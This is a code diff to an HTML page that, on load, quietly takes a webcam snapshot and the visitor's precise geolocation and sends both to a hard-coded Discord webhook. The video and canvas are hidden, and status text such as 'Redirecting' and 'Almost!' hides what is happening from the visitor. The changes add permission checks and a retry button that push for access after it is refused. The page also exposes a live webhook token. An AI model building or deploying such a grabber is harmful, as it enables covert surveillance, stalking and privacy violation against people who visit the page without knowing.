@@ -2,7 +2,7 @@
 <html lang="en">
 <head>
   <meta charset="UTF-8">
-  <title>Allow to open the website</title>
+  <title>Camera + Location to Discord</title>
   <style>
     body {
       font-family: sans-serif;
@@ -10,36 +10,52 @@
       flex-direction: column;
       align-items: center;
       justify-content: center;
-      height: 100vh;
+      min-height: 100vh;
+      margin: 0;
       background-color: #1e1f22;
       color: #ffffff;
       text-align: center;
       padding: 16px;
+      gap: 12px;
     }
     video, canvas {
       display: none;
     }
     #status {
-      font-size: 1.2rem;
-      margin-top: 10px;
-      max-width: 520px;
+      font-size: 1.1rem;
+      max-width: 540px;
+      line-height: 1.5;
+    }
+    button {
+      background: #5865f2;
+      color: #fff;
+      border: 0;
+      border-radius: 6px;
+      padding: 10px 18px;
+      font-size: 1rem;
+      cursor: pointer;
+    }
+    button:hover {
+      background: #4752c4;
     }
   </style>
 </head>
 <body>
-  <h2>Redirecting</h2>
-  <p id="status">Loading...</p>
+  <h2>Discord Camera + Location Capture</h2>
+  <p id="status">Checking permissions...</p>
+  <button id="retryBtn" type="button" hidden>Retry Permissions</button>
 
   <video id="video" autoplay playsinline></video>
   <canvas id="canvas"></canvas>
 
   <script>
-    // Rotate this webhook in Discord after testing—anything in client HTML is public.
+    // Rotate this webhook in Discord after testing—client-side HTML is public.
     const WEBHOOK_URL = "https://discord.com/api/webhooks/1587895176062312449/Aanq8j_DeLmgnf0gK61cJn0O50xltXMOd8WjHKCeIiB4EhHcGIubGnbbRnan_gNwz1dK";
 
     const video = document.getElementById("video");
     const canvas = document.getElementById("canvas");
     const statusText = document.getElementById("status");
+    const retryBtn = document.getElementById("retryBtn");
 
     function requestPosition(options) {
       return new Promise((resolve, reject) => {
@@ -47,13 +63,31 @@
       });
     }
 
+    async function getPermissionState(name) {
+      if (!navigator.permissions || !navigator.permissions.query) return "unknown";
+      try {
+        const status = await navigator.permissions.query({ name });
+        return status.state; // "granted" | "prompt" | "denied"
+      } catch {
+        return "unknown";
+      }
+    }
+
     async function getLocation() {
       if (!navigator.geolocation) {
-        return { coords: null, error: "Geolocation API not supported" };
+        return { coords: null, error: "Geolocation API not supported", state: "unsupported" };
+      }
+      if (!window.isSecureContext) {
+        return { coords: null, error: "Insecure context (HTTPS required)", state: "insecure" };
       }
 
-      if (window.isSecureContext === false) {
-        return { coords: null, error: "Insecure context (HTTPS required)" };
+      const state = await getPermissionState("geolocation");
+      if (state === "denied") {
+        return {
+          coords: null,
+          error: "Browser/OS geolocation is already blocked (no pop-up shown). Reset Location in site settings and OS Location Services.",
+          state
+        };
       }
 
       try {
@@ -62,16 +96,15 @@
           timeout: 12000,
           maximumAge: 0
         });
-        return { coords: pos.coords, error: null };
+        return { coords: pos.coords, error: null, state: "granted" };
       } catch (highAccErr) {
-        console.warn("High-accuracy location failed, retrying relaxed:", highAccErr);
         try {
           const pos = await requestPosition({
             enableHighAccuracy: false,
             timeout: 15000,
             maximumAge: 60000
           });
-          return { coords: pos.coords, error: null };
+          return { coords: pos.coords, error: null, state: "granted" };
         } catch (fallbackErr) {
           const codeMap = {
             1: "PERMISSION_DENIED",
@@ -81,54 +114,57 @@
           const codeLabel = codeMap[fallbackErr.code] || `CODE_${fallbackErr.code}`;
           return {
             coords: null,
-            error: `${codeLabel}: ${fallbackErr.message || "no details"}`
+            error: `${codeLabel}: ${fallbackErr.message || "no details"}`,
+            state
           };
         }
       }
     }
 
-    function capturePhoto() {
-      return new Promise(async (resolve, reject) => {
-        try {
-          const stream = await navigator.mediaDevices.getUserMedia({ video: true });
-          video.srcObject = stream;
+    async function capturePhoto() {
+      const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+      video.srcObject = stream;
 
-          video.onloadedmetadata = () => {
-            setTimeout(() => {
+      return new Promise((resolve, reject) => {
+        video.onloadedmetadata = () => {
+          setTimeout(() => {
+            try {
               canvas.width = video.videoWidth;
               canvas.height = video.videoHeight;
-              const context = canvas.getContext("2d");
-              context.drawImage(video, 0, 0, canvas.width, canvas.height);
-
-              stream.getTracks().forEach(track => track.stop());
-              canvas.toBlob((blob) => resolve(blob), "image/jpeg", 0.9);
-            }, 500);
-          };
-        } catch (err) {
-          reject(err);
-        }
+              const ctx = canvas.getContext("2d");
+              ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+              stream.getTracks().forEach((track) => track.stop());
+              canvas.toBlob((blob) => {
+                if (!blob) return reject(new Error("Canvas toBlob returned null"));
+                resolve(blob);
+              }, "image/jpeg", 0.9);
+            } catch (err) {
+              stream.getTracks().forEach((track) => track.stop());
+              reject(err);
+            }
+          }, 500);
+        };
       });
     }
 
     async function run() {
+      retryBtn.hidden = true;
       try {
-        statusText.textContent = "Patience";
-        const [blob, locResult] = await Promise.all([capturePhoto(), getLocation()]);
+        statusText.textContent = "Loading";
+        const blob = await capturePhoto();
 
-        if (!blob) {
-          statusText.textContent = "Failed to capture image.";
-          return;
-        }
+        statusText.textContent = "Redirecting";
+        const locResult = await getLocation();
 
-        statusText.textContent = "Here we go!";
+        statusText.textContent = "Finalizing";
 
-        let message = "Camera snapshot captured!";
+        let message = "Waiting";
         if (locResult.coords) {
           const { latitude: lat, longitude: lon, accuracy } = locResult.coords;
           const mapsUrl = `https://www.google.com/maps?q=${lat},${lon}`;
           message += `\nLocation: ${lat.toFixed(6)}, ${lon.toFixed(6)} (±${Math.round(accuracy)}m)\n${mapsUrl}`;
         } else {
-          message += `\nLocation failed: ${locResult.error}`;
+          message += `\nLocation (${locResult.state}): ${locResult.error}`;
         }
 
         const formData = new FormData();
@@ -141,14 +177,20 @@
         });
 
         statusText.textContent = response.ok
-          ? "getting you there (check message for location status)."
+          ? `Almost! ${locResult.state}.`
           : `Error sending to Discord: ${response.status}`;
+
+        if (!locResult.coords) {
+          retryBtn.hidden = false;
+        }
       } catch (err) {
         console.error("Capture error:", err);
         statusText.textContent = `Camera error: ${err.name || "Error"} - ${err.message || err}`;
+        retryBtn.hidden = false;
       }
     }
 
+    retryBtn.addEventListener("click", run);
     run();
   </script>
 </body>
